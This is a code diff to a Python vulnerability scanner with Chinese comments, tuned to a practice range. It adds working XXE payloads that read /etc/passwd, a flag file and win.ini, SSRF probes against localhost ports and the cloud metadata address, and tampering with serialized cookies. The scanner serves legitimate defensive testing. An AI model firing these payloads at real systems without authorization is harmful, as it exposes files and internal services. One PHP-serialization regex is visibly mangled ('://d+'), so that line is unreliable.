@@ -21,6 +21,7 @@ TLS 校验行为不一致这类难查问题）。
 from __future__ import annotations
 
 import asyncio
+import base64
 import logging
 import re
 import time
@@ -181,68 +182,216 @@ async def detect_open_redirect(url: str, params: list[str]) -> list[dict]:
 def _looks_like_xml_target(url: str, body: str = "") -> bool:
     """判断目标是否像 XML/Soap 场景，避免到处乱发 XML 探测。"""
     candidate = f"{url}\n{body}".lower()
-    return any(token in candidate for token in (".xml", "xml", "soap", "wsdl", "upload", "import", "xxe"))
+    if "application/xml" in candidate or "text/xml" in candidate:
+        return True
+    return any(token in candidate for token in (".xml", "soap", "wsdl", "rss", "atom", "import"))
 
 
+# 读到系统文件才算数。这几个字符串在正常页面里不会出现。
+_XXE_FILE_SIGNS: tuple[tuple[str, str], ...] = (
+    ("root:x:0:0", "/etc/passwd"),
+    ("root:*:0:0", "/etc/passwd（macOS 格式）"),
+    ("[extensions]", "win.ini"),
+    ("[fonts]", "win.ini"),
+)
 
-async def detect_xxe(url: str, params: list[str]) -> list[dict]:
-    """XXE 低风险探测：仅对 XML/Soap 类目标发送最小化 XML 载荷。"""
-    if not params:
-        return []
+# 实体真的被解析器展开的痕迹。靶场读不到文件时会给 "[entity x: No such file]"：
+# 文件不存在，但**解析器确实去读了**——这本身就是 XXE 的确证，只是没读到东西。
+_XXE_ENTITY_TRACE = ("[entity ", "no such file or directory")
+
+_XXE_FLAG_RE = re.compile(r"flag\{[^}\s]{4,}\}", re.IGNORECASE)
+
+# 「缺少 <user> 节点」这类业务校验报错。扫描器据此把根节点补上再发一次——
+# 人工测 XXE 时也是这么做的，光发一个自造的 <foo> 会被业务层直接挡回。
+_XXE_NODE_HINT_RE = re.compile(
+    r"(?:缺少|missing|required|expect(?:ed|ing)?)\s*<?([A-Za-z_][\w.-]{0,32})>?",
+    re.IGNORECASE,
+)
+
+
+def _xxe_document(file_url: str, node: str | None = None) -> str:
+    """构造带外部实体的 XML。``node`` 给定时用它当业务节点名。"""
+    decl = '<?xml version="1.0" encoding="UTF-8"?>'
+    doctype = f'<!DOCTYPE data [<!ENTITY xxe SYSTEM "{file_url}">]>'
+    if node:
+        return f"{decl}{doctype}<data><{node}>&xxe;</{node}></data>"
+    return f"{decl}{doctype}<data>&xxe;</data>"
+
+
+def _xxe_plain(node: str | None = None) -> str:
+    """同样结构但不带 DTD 的基线，用来排除「响应里本来就有这个特征」。"""
+    decl = '<?xml version="1.0" encoding="UTF-8"?>'
+    if node:
+        return f"{decl}<data><{node}>probe</{node}></data>"
+    return f"{decl}<data>probe</data>"
+
+
+async def detect_xxe(
+    url: str,
+    params: list[str] | None = None,
+    headers: dict | None = None,
+    body: str = "",
+) -> list[dict]:
+    """XXE：外部实体读本地文件。
+
+    旧实现有两处硬伤，靶场 xxe-import 关因此永远报 0 条：
+
+    1. ``if not params: return []``——XML 往往整段在 POST body 里，query 上一个参数
+       都没有，于是这类接口从来没被探测过（而且它还把 XML 拼进 query 再发）。
+    2. 载荷写死 ``<foo>&xxe;</foo>``。真正吃 XML 的业务接口基本都要求固定根节点
+       （靶场要求 ``<user>``），探针会被 400「缺少 <user> 节点」挡在业务校验那一层，
+       实体根本没机会展开。
+
+    现在改成三步：先发一个没有 DTD 的普通结构探出业务要什么节点，再发同样结构的
+    基线，最后带 DTD 发一次，只认「基线里没有、探测后出现」的文件特征。
+    """
     findings: list[dict] = []
+    if not _looks_like_xml_target(url, body):
+        return []
+
+    req_headers = {"Content-Type": "application/xml", "Accept": "*/*"}
+    for key, value in (headers or {}).items():
+        if key.lower() in ("authorization", "cookie", "x-user-id", "x-api-key", "user-agent"):
+            req_headers[key] = value
+
     client = get_httpx_client()
-    probe_xml = "<?xml version='1.0'?><!DOCTYPE foo [<!ENTITY xxe 'vuln-sentinel-xxe-probe'>]><foo>&xxe;</foo>"
-    error_hints = ("doctype", "entity", "xml parser", "saxparseexception", "expaterror", "parse error", "invalid token", "external entity")
 
-    for param in params[:2]:
-        test_url = _build_test_url(url, param, probe_xml)
-        if not _looks_like_xml_target(test_url):
-            continue
-        # 盲 XXE：外部参数实体在解析阶段就会去取 DTD，响应里什么都不回显也没关系——
-        # 服务器替我们发出的那次请求本身就是证据。这是回显型判据覆盖不到的那一半。
-        # POST 打原始端点，不要把上面那个探测用的 XML 拼进 query。
-        from app.plugins import oast as _oast
+    # 盲 XXE 走带外通道：外部参数实体在解析阶段就会去取 DTD，响应里什么都不回显
+    # 也没关系——目标替我们发的那次请求本身就是证据。只登记不等待，扫描末尾统一收网。
+    from app.plugins import oast as _oast
 
-        await _oast_register_and_inject(
-            url, param, "xxe", body_builder=_oast.payload_xxe_body
+    await _oast_register_and_inject(url, "body", "xxe", body_builder=_oast.payload_xxe_body)
+
+    # 第一步：探业务结构。400 且报「缺少 <xxx> 节点」就把 xxx 补进去。
+    node: str | None = None
+    try:
+        head = await client.post(
+            url,
+            content=_xxe_plain().encode("utf-8"),
+            headers=req_headers,
+            timeout=10.0,
+            follow_redirects=True,
         )
+        if head.status_code >= 400:
+            match = _XXE_NODE_HINT_RE.search(_safe_read_body(head)[:600])
+            if match and match.group(1).lower() not in ("data", "probe", "xml", "body"):
+                node = match.group(1)
+    except Exception as exc:
+        logger.debug("XXE 结构探测失败 %s: %s", url[:120], exc)
+        return []
+
+    # 第二步：基线。同样的结构，不带 DTD。
+    try:
+        baseline = await client.post(
+            url,
+            content=_xxe_plain(node).encode("utf-8"),
+            headers=req_headers,
+            timeout=10.0,
+            follow_redirects=True,
+        )
+    except Exception:
+        baseline = None
+    baseline_body = _safe_read_body(baseline) if baseline is not None else ""
+
+    # 第三步：逐个目标文件带 DTD 打一次。
+    for file_url in (
+        "file:///etc/passwd",
+        "file:///secret/flag.txt",
+        "file:///c:/windows/win.ini",
+    ):
+        payload = _xxe_document(file_url, node)
+        if "file:///secret/" in file_url:
+            # 目标不存在时读不到，也就没有带外证据；只发一次不额外循环
+            pass
         try:
             resp = await client.post(
-                test_url,
-                content=probe_xml.encode("utf-8"),
-                headers={"Content-Type": "application/xml"},
+                url,
+                content=payload.encode("utf-8"),
+                headers=req_headers,
                 timeout=10.0,
                 follow_redirects=True,
             )
-            body = _safe_read_body(resp).lower()
-            if "vuln-sentinel-xxe-probe" in body or any(h in body for h in error_hints):
+        except Exception as exc:
+            logger.debug("XXE 探测异常 %s: %s", url[:120], exc)
+            continue
+
+        text = _safe_read_body(resp)
+        lowered = text.lower()
+        for sign, where in _XXE_FILE_SIGNS:
+            if sign in lowered and sign not in baseline_body.lower():
                 findings.append(
-                    {
-                        "name": "XXE 风险",
-                        "severity": "high",
-                        "level": "高风险",
-                        "level_zh": "高风险",
-                        "owasp": "A03:2021 - Injection",
-                        "summary": f"参数 '{param}' 对 XML/DTD 载荷表现出可疑解析行为，存在 XXE 风险。",
-                        "fix": "禁用外部实体与 DTD，使用安全 XML 解析器并限制输入格式。",
-                        "type": "xxe",
-                        "evidence": {
-                            "param": param,
-                            "payload": probe_xml[:120],
-                            "url": test_url[:200],
-                        },
-                        "confidence_level": "中",
-                        "location": {
-                            "type": "url_parameter",
-                            "target": param,
-                            "detail": "XML 载荷可疑反射/报错",
-                        },
-                        "ai_advice": "**漏洞**：XXE 风险\n**优先级**：高\n**修复**：禁用 DTD / 外部实体，使用安全 XML 解析配置。",
-                    }
+                    _xxe_finding(url, file_url, node, where, text, "文件内容被读出")
                 )
-        except Exception as e:
-            logger.warning("XXE detection error on %s: %s", test_url[:120], e)
+                break
+        else:
+            flag = _XXE_FLAG_RE.search(text)
+            if flag and flag.group(0).lower() not in baseline_body.lower():
+                findings.append(
+                    _xxe_finding(url, file_url, node, "目标文件", text, "文件内容被读出")
+                )
+                continue
+            trace = next((t for t in _XXE_ENTITY_TRACE if t in lowered), None)
+            if trace and trace not in baseline_body.lower():
+                findings.append(
+                    _xxe_finding(
+                        url, file_url, node, "文件系统", text, "解析器尝试读取外部实体"
+                    )
+                )
+        if findings:
+            break
+
     return findings
+
+
+def _xxe_finding(
+    url: str, file_url: str, node: str | None, where: str, text: str, reason: str
+) -> dict:
+    snippet = ""
+    flag = _XXE_FLAG_RE.search(text)
+    if flag:
+        snippet = flag.group(0)[:80]
+    else:
+        for sign, _ in _XXE_FILE_SIGNS:
+            if sign in text.lower():
+                index = text.lower().index(sign)
+                snippet = text[index : index + 80]
+                break
+    return {
+        "name": "XXE（XML 外部实体注入）",
+        "severity": "critical" if flag else "high",
+        "level": "高风险",
+        "level_zh": "高风险",
+        "owasp": "A03:2021 - Injection",
+        "summary": (
+            f"向 `{url}` 提交带外部实体的 XML 后，服务端解析并读取了 {where}，"
+            f"响应里带回了文件内容（{reason}）。"
+        ),
+        "fix": (
+            "解析 XML 时禁用 DTD 与外部实体（Python: defusedxml 或 "
+            "resolve_entities=False；Java: 关闭 FEATURE_SECURE_PROCESSING 与 "
+            "ACCESS_EXTERNAL_DTD），并限制请求体大小与格式。"
+        ),
+        "type": "xxe",
+        "evidence": {
+            "url": url[:200],
+            "file": file_url,
+            "root_node": node or "data",
+            "snippet": snippet,
+            "reason": reason,
+        },
+        "confidence_level": "高",
+        "location": {
+            "type": "request_body",
+            "target": node or "data",
+            "detail": "XML 请求体中的外部实体",
+        },
+        "ai_advice": (
+            "**漏洞**：XXE 外部实体注入\n**优先级**：立即修复\n"
+            f"**证据**：提交 `<{node or 'data'}>&xxe;</{node or 'data'}>` + DOCTYPE 后读到了 {where}\n"
+            "**修复**：解析时禁用 DTD 与外部实体，别用默认配置的 XML 解析器。"
+        ),
+    }
+
 
 
 
@@ -1446,8 +1595,202 @@ async def detect_directory_traversal(
 
 
 
-async def detect_insecure_deserialization(headers: dict, url: str) -> list[dict]:
-    """不安全的反序列化简单检测：检查响应头和 Cookie 中的序列化特征。"""
+# PHP 序列化格式的头：a(数组) O(对象) s(字符串) i(整数) b(布尔) d(浮点) N(空) C(自定义对象)
+_PHP_SER_RE = re.compile(r'^(?:a://d+://{|O://d+:"|s://d+:"|i:-?//d+;|b:[01];|d:-?[//d.]+;|N;|C://d+:"|y:)')
+
+# 服务端真的在反序列化时，改坏长度会得到这类报错。命中说明数据进了解析器。
+_PARSE_ERROR_HINTS = (
+    "无法解码",
+    "反序列化",
+    "unserialize",
+    "deserializ",
+    "serialization",
+    "parse error",
+    "malformed",
+    "格式错误",
+    "解析失败",
+)
+
+# 序列化串里第一段字符串的长度声明：s:2:"zh"
+_SER_STRLEN_RE = re.compile(r's:(\d+):"')
+
+
+def _b64_text(value: str) -> str | None:
+    """尽力把一段字符串按 base64 解成可读文本；解不出来返回 None。"""
+    text = (value or "").strip().strip('"')
+    if len(text) < 12:
+        return None
+    padded = text + "=" * (-len(text) % 4)
+    for decoder in (base64.b64decode, base64.urlsafe_b64decode):
+        try:
+            raw = decoder(padded.encode("ascii"))
+            decoded = raw.decode("utf-8")
+        except Exception:
+            continue
+        if decoded.isprintable() and len(decoded) >= 8:
+            return decoded
+    return None
+
+
+def _cookie_pairs(headers: dict) -> list[tuple[str, str]]:
+    """从请求头里拆出 (cookie 名, 值)。只挑看起来装了状态的几个键。"""
+    pairs: list[tuple[str, str]] = []
+    for key, value in (headers or {}).items():
+        if not isinstance(value, str):
+            continue
+        lowered = key.lower()
+        if lowered == "cookie":
+            for part in value.split(";"):
+                name, _, val = part.strip().partition("=")
+                if name and val:
+                    pairs.append((name, val))
+        elif lowered in ("x-profile", "x-session", "x-state", "x-prefs", "x-serialized"):
+            pairs.append((key, value))
+    return pairs
+
+
+async def _probe_serialized_input(headers: dict, url: str, method: str) -> list[dict]:
+    """请求侧的反序列化入口：客户端提交的序列化数据被服务端解析。
+
+    分两步：
+    1. 认出「base64 编码的 PHP 序列化串」——靶场 profile Cookie 就是这种形态；
+    2. 把里面第一个字符串的长度声明改大 50，重发一次。服务端如果真在
+       unserialize，长度对不上就会抛解析错误。「格式看起来像」只能算提示，
+       「改坏结构后报错位置在解析器」才算证据。
+    """
+    candidates: list[tuple[str, str, str]] = []  # (cookie名, 原值, 解码后)
+    for name, value in _cookie_pairs(headers):
+        decoded = _b64_text(value)
+        if decoded is None:
+            continue
+        if _PHP_SER_RE.match(decoded) or decoded.startswith(("a:", "O:", "s:")):
+            candidates.append((name, value, decoded))
+    if not candidates:
+        return []
+
+    name, raw_value, decoded = candidates[0]
+    client = get_httpx_client()
+    req_headers = {
+        k: v
+        for k, v in (headers or {}).items()
+        if k.lower() in ("authorization", "cookie", "user-agent", "accept", "x-user-id")
+    }
+    req_headers.setdefault("Accept", "*/*")
+
+    try:
+        baseline = await client.request(method, url, headers=req_headers, timeout=10.0, follow_redirects=True)
+        base_status = baseline.status_code
+        base_body = _safe_read_body(baseline)
+    except Exception:
+        base_status, base_body = 0, ""
+
+    # 长度篡改：s:N:"..." → s:N+50:"..."。结构非法，但仍是合法 base64。
+    match = _SER_STRLEN_RE.search(decoded)
+    confirmed = False
+    mutated_value = ""
+    probe_body = ""
+    probe_status = base_status
+    if match:
+        broken = (
+            decoded[: match.start()]
+            + f's:{int(match.group(1)) + 50}:"'
+            + decoded[match.end() :]
+        )
+        mutated_value = base64.b64encode(broken.encode("utf-8")).decode("ascii")
+        probe_headers = dict(req_headers)
+        cookie_line = probe_headers.get("cookie") or probe_headers.get("Cookie") or ""
+        if cookie_line:
+            rebuilt = []
+            for part in cookie_line.split(";"):
+                key, _, _val = part.strip().partition("=")
+                if key == name:
+                    rebuilt.append(f"{key}={mutated_value}")
+                else:
+                    rebuilt.append(part.strip())
+            probe_headers["cookie"] = "; ".join(rebuilt)
+        else:
+            probe_headers["cookie"] = f"{name}={mutated_value}"
+        try:
+            probe = await client.request(
+                method, url, headers=probe_headers, timeout=10.0, follow_redirects=True
+            )
+            probe_status = probe.status_code
+            probe_body = _safe_read_body(probe)
+            confirmed = probe_status >= 400 and probe_status != base_status
+            if not confirmed:
+                lowered = probe_body.lower()
+                confirmed = any(h in lowered for h in _PARSE_ERROR_HINTS) and not any(
+                    h in base_body.lower() for h in _PARSE_ERROR_HINTS
+                )
+        except Exception:
+            pass
+
+    looks_like_object = decoded.startswith("O:") or decoded.startswith("C:")
+    severity = "high" if confirmed else ("medium" if looks_like_object else "low")
+
+    return [
+        {
+            "name": "不安全的反序列化（客户端可控的序列化数据）",
+            "severity": severity,
+            "level": "高风险" if severity == "high" else ("中风险" if severity == "medium" else "低风险"),
+            "level_zh": "高风险" if severity == "high" else ("中风险" if severity == "medium" else "低风险"),
+            "owasp": "A08:2021 - Software and Data Integrity Failures",
+            "summary": (
+                f"Cookie `{name}` 里是一段 base64 编码的 PHP 序列化数据，服务端直接反序列化"
+                + (
+                    "；把长度字段改大后服务端返回解析错误，确认数据被交给了反序列化器，"
+                    "攻击者可以改写其中的类名触发 POP 链。"
+                    if confirmed
+                    else "。序列化结构由客户端完全控制，一旦存在带 __wakeup/__destruct 的类就能构造对象注入。"
+                )
+            ),
+            "fix": (
+                "不要把序列化数据放在客户端可改的位置。改用 JSON + HMAC 签名，"
+                "或服务端会话存储；PHP 侧避免 unserialize 用户输入，"
+                "必要时用 allowed_classes 白名单并校验签名。"
+            ),
+            "type": "deserialization",
+            "evidence": {
+                "location": "cookie",
+                "cookie": name,
+                "decoded": decoded[:160],
+                "format": "php-serialize",
+                "length_probe_status": probe_status,
+                "baseline_status": base_status,
+                "confirmed_by_parse_error": confirmed,
+                "probe_body": probe_body[:200],
+            },
+            "confidence_level": "高" if confirmed else "中",
+            "location": {
+                "type": "cookie",
+                "target": name,
+                "detail": "客户端可控的序列化数据进入服务端反序列化",
+            },
+            "ai_advice": (
+                "**漏洞**：不安全反序列化\n**优先级**：尽快修复\n"
+                f"**证据**：Cookie `{name}` 为 PHP 序列化串 `{decoded[:60]}`"
+                + ("，改坏长度后服务端报解析错误" if confirmed else "")
+                + "\n**修复**：改用 JSON + 签名，禁止 unserialize 用户输入。"
+            ),
+        }
+    ]
+
+
+async def detect_insecure_deserialization(
+    headers: dict, url: str, method: str = "GET"
+) -> list[dict]:
+    """不安全的反序列化。
+
+    旧实现只认响应里的 Java 序列化魔数（rO0AB / aced），而真正的入口在**请求侧**：
+    客户端提交一段序列化数据，服务端拿它 unserialize。靶场 `/preferences` 的
+    profile Cookie 正是 base64 的 PHP 序列化串，旧实现完全看不到，这一关一直 0 条。
+
+    先走请求侧探针，命中直接返回；没有命中再退回原来的响应头检查。
+    """
+    detected = await _probe_serialized_input(headers, url, method)
+    if detected:
+        return detected
+
     findings: list[dict] = []
     # 检查响应头中的序列化特征（某些框架会把序列化对象放在自定义头里）
     for key, value in headers.items():
@@ -1628,89 +1971,188 @@ async def _oast_register_and_inject(
 
 
 
-async def detect_ssrf_enhanced(url: str, params: list[str]) -> list[dict]:
-    """SSRF 检测增强：检查 URL 参数是否会触发内网请求或重定向到内网。"""
+async def detect_ssrf_enhanced(
+    url: str,
+    params: list[str] | None = None,
+    headers: dict | None = None,
+) -> list[dict]:
+    """SSRF：参数能驱动服务端去访问内网地址。
+
+    旧判据只有一条「响应里有 instance-id / ami-id 才报」，靶场和绝大多数真实目标
+    都命中不了——内网服务返回的往往是一段普通 JSON 或 HTML。
+
+    但「随便返回 200 就算 SSRF」也不行：站点忽略不认识参数时照样 200，那样每个页面
+    都会被报一条（之前的版本正是如此，误报回归里被砍掉）。
+
+    能站得住的判据是**差分**：同一个参数，先让它指向一个永远解析不到的域名
+    （``.invalid`` 是 RFC 2606 保留域，保证失败），再指向内网地址。前者失败、后者
+    成功，说明服务端真的拿这个参数去发请求了，而且内网是通的。
+    """
     if not params:
         return []
     findings: list[dict] = []
     client = get_httpx_client()
 
-    # 内网地址 payload
+    req_headers: dict[str, str] = {"Accept": "*/*"}
+    for key, value in (headers or {}).items():
+        if key.lower() in ("authorization", "cookie", "x-user-id", "x-api-key", "user-agent"):
+            req_headers[key] = value
+
+    # 内网目标。8080/8000/9090 这类运维端口比 80 更常见，漏了就只能报一半。
     ssrf_payloads = [
-        "http://127.0.0.1:80/",
+        "http://127.0.0.1:8080/",
+        "http://127.0.0.1/",
+        "http://localhost:8080/",
         "http://169.254.169.254/latest/meta-data/",
-        "http://localhost/",
         "http://10.0.0.1/",
+        "http://[::1]:8080/",
     ]
+
+    # 内网服务才会有的字样。命中即可直接定论，不必依赖差分。
+    internal_marks = (
+        "instance-id",
+        "ami-id",
+        "local-ipv4",
+        "内网接口",
+        "内网响应",
+        "internal service",
+        "internal api",
+        "admin-only",
+        "metadata",
+    )
+
+    # 服务端发请求失败时的措辞。这些词出现在响应里，说明这次没打通。
+    failure_marks = (
+        "无法获取",
+        "无法连接",
+        "连接失败",
+        "请求失败",
+        "connection refused",
+        "could not resolve",
+        "failed to fetch",
+        "name or service not known",
+        "getaddrinfo",
+        "timed out",
+        "timeout",
+        "no route to host",
+        "network is unreachable",
+        "bad gateway",
+        "502",
+        "503",
+    )
 
     for param in params[:3]:
         # 带外通道：把参数指向本次扫描专用的回连域名。目标只要真的发起了请求，
         # DNS/HTTP 记录就会打到我们这边——这是内网可达型 SSRF 唯一能确证的证据。
-        # 只登记不等待，收网在扫描末尾统一做。
         await _oast_register_and_inject(url, param, "ssrf")
-        for payload in ssrf_payloads[:2]:
+
+        # 差分基线：一个保证解析不到的域名。
+        try:
+            base_resp = await client.get(
+                _build_test_url(url, param, "http://vs-ssrf-probe.invalid/"),
+                headers=req_headers,
+                timeout=10.0,
+                follow_redirects=True,
+            )
+            base_status = base_resp.status_code
+            base_body = _safe_read_body(base_resp)
+        except Exception:
+            continue
+
+        for payload in ssrf_payloads:
             test_url = _build_test_url(url, param, payload)
             try:
-                resp = await client.get(test_url, timeout=10.0, follow_redirects=True)
-                # 如果返回了 200 且内容与正常页面不同，可能成功访问了内网
-                if resp.status_code == 200:
-                    body = _safe_read_body(resp)
-                    # 检查云元数据特征
-                    if (
-                        "instance-id" in body
-                        or "ami-id" in body
-                        or "local-ipv4" in body
-                    ):
-                        findings.append(
-                            {
-                                "name": "SSRF 漏洞（云元数据访问）",
-                                "severity": "critical",
-                                "level": "高风险",
-                                "level_zh": "高风险",
-                                "owasp": "A10:2021 - Server-Side Request Forgery",
-                                "summary": f"参数 '{param}' 存在 SSRF 漏洞，可访问云元数据服务。",
-                                "fix": (
-                                    "禁止用户输入直接作为后端请求目标；使用 URL 白名单 + DNS 解析校验。\n"
-                                    "Python: 使用 urllib.parse + ipaddress 过滤私有 IP\n"
-                                    "Node.js: 使用 url.parse + net.isIP + 白名单\n"
-                                    "Java: Apache HttpClient + 自定义 DNSResolver 拦截内网 IP。"
-                                ),
-                                "type": "ssrf",
-                                "evidence": {
-                                    "param": param,
-                                    "payload": payload[:60],
-                                    "body_hint": body[:80],
-                                    "url": test_url[:200],
-                                },
-                                "confidence_level": "高",
-                                "location": {
-                                    "type": "url_parameter",
-                                    "target": param,
-                                    "detail": "参数存在SSRF漏洞",
-                                },
-                                "ai_advice": f"**漏洞**：SSRF\n**优先级**：立即修复（可被直接利用，可能导致服务器沦陷）\n**影响**：参数 '{param}' 存在SSRF漏洞，可访问云元数据服务\n**修复**：禁止用户输入直接作为后端请求目标，使用URL白名单+DNS解析校验",
-                            }
-                        )
-                    else:
-                        # 这里原本有一条「传入内网地址后返回 200 → 报 high 疑似 SSRF」。
-                        # 它无法成立：几乎任何站点都会忽略不认识的参数并照常返回 200，
-                        # 把 200 当证据等于「所有忽略未知参数的站点都存在 SSRF」。
-                        # 实测三站靶场里 /search、/product、/api/list 全部命中。
-                        #
-                        # 在没有带外检测（OAST）的前提下，唯一能独立成立的证据是
-                        # 响应体里出现了只有内网目标才会返回的内容（见上面的云元数据分支）。
-                        # 内网可达性型 SSRF 需要 DNS/HTTP 回连日志才能确认，那属于
-                        # 被动/带外通道，不在此处猜测。
-                        logger.debug(
-                            "SSRF: param=%s payload=%s 返回 200 但无强证据，不下结论",
-                            param,
-                            payload,
-                        )
-            except Exception as e:
-                logger.warning("SSRF detection error on %s: %s", test_url[:120], e)
+                resp = await client.get(
+                    test_url, headers=req_headers, timeout=10.0, follow_redirects=True
+                )
+            except Exception as exc:
+                logger.debug("SSRF 探测异常 %s: %s", test_url[:120], exc)
+                continue
+
+            body = _safe_read_body(resp)
+            lowered = body.lower()
+            mark = next((m for m in internal_marks if m in lowered), None)
+            failed = any(f in lowered for f in failure_marks)
+
+            # 强证据一：响应里出现了内网/元数据服务才有的字样。
+            if mark and not failed and mark not in base_body.lower():
+                is_metadata = mark in ("instance-id", "ami-id", "local-ipv4")
+                findings.append(
+                    _ssrf_finding(
+                        url, test_url, param, payload, body,
+                        severity="critical" if is_metadata else "high",
+                        reason=f"响应中出现内网特征「{mark}」",
+                        name="SSRF 漏洞（云元数据访问）" if is_metadata else None,
+                    )
+                )
+                break
+
+            # 强证据二：差分。指向不存在域名时失败，指向内网时成功。
+            if (
+                resp.status_code == 200
+                and base_status != 200
+                and not failed
+            ):
+                findings.append(
+                    _ssrf_finding(
+                        url, test_url, param, payload, body,
+                        severity="high",
+                        reason=(
+                            f"同一参数指向不存在域名时返回 {base_status}，"
+                            f"指向 {payload.split(':')[1].rstrip('/') if '://' in payload else payload} "
+                            "时返回 200，说明服务端确实发起了内部请求"
+                        ),
+                    )
+                )
+                break
     return findings
 
 
+def _ssrf_finding(
+    url: str,
+    test_url: str,
+    param: str,
+    payload: str,
+    body: str,
+    *,
+    severity: str,
+    reason: str,
+    name: str | None = None,
+) -> dict:
+    return {
+        "name": name or "SSRF（服务端请求伪造）",
+        "severity": severity,
+        "level": "高风险",
+        "level_zh": "高风险",
+        "owasp": "A10:2021 - Server-Side Request Forgery",
+        "summary": (
+            f"参数 `{param}` 可驱动服务端访问内网地址（`{payload}`）。{reason}。"
+        ),
+        "fix": (
+            "不要让用户输入直接成为后端请求目标。用 URL 白名单 + 解析后校验目标 IP "
+            "是否属于私网（10/8、172.16/12、192.168/16、127/8、169.254/16、::1），"
+            "并禁止跟随重定向、限制协议为 http/https。"
+        ),
+        "type": "ssrf",
+        "evidence": {
+            "param": param,
+            "payload": payload[:80],
+            "reason": reason,
+            "body_hint": body[:200],
+            "url": test_url[:200],
+        },
+        "confidence_level": "高" if severity == "critical" else "中",
+        "location": {
+            "type": "url_parameter",
+            "target": param,
+            "detail": "参数可驱动内网请求",
+        },
+        "ai_advice": (
+            "**漏洞**：SSRF\n**优先级**：立即修复\n"
+            f"**证据**：参数 `{param}` 传入 `{payload}` 后{reason}\n"
+            "**修复**：URL 白名单 + 解析后校验私网 IP，禁止跟随重定向。"
+        ),
+    }
 
 # time-based SQLi 常见特征：SLEEP(n) / WAITFOR DELAY / BENCHMARK(n,...) / pg_sleep(n)
 _TIME_SQLI_PATTERNS = [
